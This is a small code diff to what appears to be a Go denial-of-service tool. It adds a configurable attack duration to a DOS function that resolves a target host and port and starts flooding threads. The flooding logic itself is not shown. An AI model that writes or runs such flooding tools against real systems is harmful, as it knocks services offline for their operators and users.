@@ -15,7 +15,7 @@ import (
 
 var wg sync.WaitGroup
 
-func DOS(target string, port int, threads int, payloadSize int) {
+func DOS(target string, port int, threads int, payloadSize int, duration int) {
 
 	// get ip from domain
 	targetaddr, err := net.ResolveTCPAddr("tcp", target+":"+fmt.Sprint(port))
@@ -27,7 +27,7 @@ func DOS(target string, port int, threads int, payloadSize int) {
 
 	//srcAddr := &net.IPAddr{IP: net.ParseIP("0.0.0.0")}
 	// run for 60 seconds
-	ticker := time.NewTicker(time.Duration(60) * time.Second)
+	ticker := time.NewTicker(time.Duration(duration) * time.Second)
 
 	for i := 0; i < threads; i++ {
 		wg.Add(1)
